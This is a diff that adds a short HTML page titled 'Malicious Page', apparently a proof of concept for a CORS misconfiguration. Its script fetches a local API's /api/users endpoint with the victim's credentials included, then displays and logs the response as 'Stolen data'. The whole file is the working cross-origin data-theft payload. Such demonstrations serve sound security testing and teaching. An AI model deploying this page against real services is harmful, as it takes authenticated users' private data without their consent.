@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Malicious Page</title>
+</head>
+<body>
+  <h1>Stealing API data cross-origin...</h1>
+  <pre id="stolen"></pre>
+
+  <script>
+    fetch("http://127.0.0.1:5001/api/users", {
+      credentials: "include"
+    })
+    .then(r => r.json())
+    .then(data => {
+      document.getElementById("stolen").textContent =
+        JSON.stringify(data, null, 2);
+      console.log("Stolen data:", data);
+    });
+  </script>
+</body>
+</html>
